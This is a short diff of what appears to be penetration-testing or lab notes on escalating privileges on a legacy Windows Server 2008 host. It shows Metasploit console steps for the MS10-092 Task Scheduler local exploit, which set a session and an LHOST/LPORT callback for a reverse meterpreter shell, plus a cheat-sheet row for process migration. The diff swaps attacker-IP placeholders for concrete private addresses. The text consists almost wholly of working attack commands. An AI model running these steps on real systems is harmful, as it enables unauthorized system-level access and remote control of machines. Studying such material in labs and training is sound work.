@@ -123,7 +123,7 @@ meterpreter > background
 # 3. Load the Metasploit module
 msf6 > use exploit/windows/local/ms10_092_schelevator
 msf6 exploit(windows/local/ms10_092_schelevator) > set SESSION 1
-msf6 exploit(windows/local/ms10_092_schelevator) > set LHOST <ATTACKER_IP>
+msf6 exploit(windows/local/ms10_092_schelevator) > set LHOST 172.16.5.200
 msf6 exploit(windows/local/ms10_092_schelevator) > set LPORT 4443
 
 # 4. Execute the exploit
@@ -209,7 +209,7 @@ LEGACY SERVER 2008 ESCALATION
 |Check Arch|`wmic os get OSArchitecture`|
 |Migrate Process|`meterpreter > migrate <PID>`|
 |Load MS10-092|`use exploit/windows/local/ms10_092_schelevator`|
-|Set Options|`set SESSION 1`, `set LHOST <IP>`, `set LPORT <PORT>`|
+|Set Options|`set SESSION 1`, `set LHOST 172.16.5.25`, `set LPORT <PORT>`|
 |Verify Access|`meterpreter > getuid`|
 
 ---
